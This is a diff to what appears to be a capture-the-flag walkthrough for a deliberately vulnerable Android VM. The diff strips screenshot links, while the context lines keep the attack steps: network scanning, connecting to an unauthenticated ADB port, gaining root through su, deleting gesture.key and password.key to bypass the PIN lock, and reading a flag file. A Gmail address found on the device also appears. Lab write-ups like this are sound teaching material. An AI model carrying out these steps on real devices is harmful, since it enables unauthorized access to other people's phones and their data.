@@ -73,7 +73,7 @@ The attack chain required **no complex exploits** — only a misconfigured Andro
 netdiscover -r 192.168.56.0/24
 ```
 
-<img src="screenshots/netdiscover__6_.png" alt="Netdiscover — Target identified at 192.168.56.135" width="750"/>
+
 
 ---
 
@@ -83,7 +83,7 @@ netdiscover -r 192.168.56.0/24
 sudo nmap -p- 192.168.56.135
 ```
 
-<img src="screenshots/nmap_results__5_.png" alt="Nmap scan — ports 5555, 8080, 22000 open" width="750"/>
+
 
 Three ports open:
 - **5555/tcp** — ADB (Android Debug Bridge)
@@ -96,7 +96,7 @@ Three ports open:
 
 Browsing `http://192.168.56.135:8080` reveals the mission context:
 
-<img src="screenshots/port_8080.png" alt="Port 8080 — Agent S clue and 6666666666 reference" width="750"/>
+
 
 Key clue: **Last known information from Agent "S" is `6666666666`**
 
@@ -109,9 +109,7 @@ sudo apt install adb
 adb connect 192.168.56.135:5555
 ```
 
-<img src="screenshots/adb-install.png" alt="ADB installation on Kali Linux" width="750"/>
 
-<img src="screenshots/adb_connect.png" alt="ADB connected to 192.168.56.135:5555 without authentication" width="750"/>
 
 ✅ Connected immediately — **no authentication required**.
 
@@ -124,7 +122,7 @@ adb shell
 whoami
 ```
 
-<img src="screenshots/adb_shell.png" alt="ADB shell — uid=2000 (shell)" width="750"/>
+
 
 Shell obtained as `uid=2000 (shell)` — a restricted but privileged ADB user.
 
@@ -138,13 +136,13 @@ pwd
 ls /
 ```
 
-<img src="screenshots/pwd_scan.png" alt="su root — uid=0 gained, full filesystem accessible" width="750"/>
+
 
 `su root` executed **without any password prompt** — instant root.
 
 The Android home screen confirms the device environment:
 
-<img src="screenshots/open_android.png" alt="Android home screen — SimpleSSHD, Server for PHP, X-plore, Terminal Emulator" width="600"/>
+
 
 ---
 
@@ -152,7 +150,7 @@ The Android home screen confirms the device environment:
 
 The device boots to a PIN lock screen:
 
-<img src="screenshots/investigator.png" alt="Android lock screen — PIN prompt" width="450"/>
+
 
 With root, enumerate `/data/system`:
 
@@ -160,7 +158,7 @@ With root, enumerate `/data/system`:
 ls /data/system
 ```
 
-<img src="screenshots/system_data.png" alt="/data/system — gesture.key and password.key visible" width="750"/>
+
 
 Delete both authentication key files:
 
@@ -169,7 +167,7 @@ rm /data/system/gesture.key
 rm /data/system/password.key
 ```
 
-<img src="screenshots/rm_gesture_password.png" alt="Deleting gesture.key and password.key" width="750"/>
+
 
 Reboot to apply:
 
@@ -177,7 +175,7 @@ Reboot to apply:
 adb reboot
 ```
 
-<img src="screenshots/adb_reboot.png" alt="Device rebooted via adb reboot" width="750"/>
+
 
 ✅ Lock screen removed on next boot.
 
@@ -189,11 +187,11 @@ After unlocking, the SMS app reveals the flag path:
 
 **From (666) 666-6666:**
 
-<img src="screenshots/66666666666.png" alt="SMS from 666-666-6666 with Telegram link" width="450"/>
+
 
 **From (999) 999-9999:**
 
-<img src="screenshots/road_to_flag.png" alt="SMS from 999-999-9999 — 'Your flag is in next chat'" width="450"/>
+
 
 ---
 
@@ -203,7 +201,7 @@ After unlocking, the SMS app reveals the flag path:
 find / -name "*flag*" 2>/dev/null
 ```
 
-<img src="screenshots/find_perm.png" alt="find results — /data/root/flag.txt located" width="750"/>
+
 
 `/data/root/flag.txt` identified (also reveals a Google account: `sivaneshkumar121@gmail.com`).
 
@@ -215,7 +213,7 @@ find / -name "*flag*" 2>/dev/null
 cat /data/root/flag.txt
 ```
 
-<img src="screenshots/flag_txt.png" alt="cat /data/root/flag.txt — Secret Key: 259148637" width="750"/>
+
 
 ```
 Great Move !!!
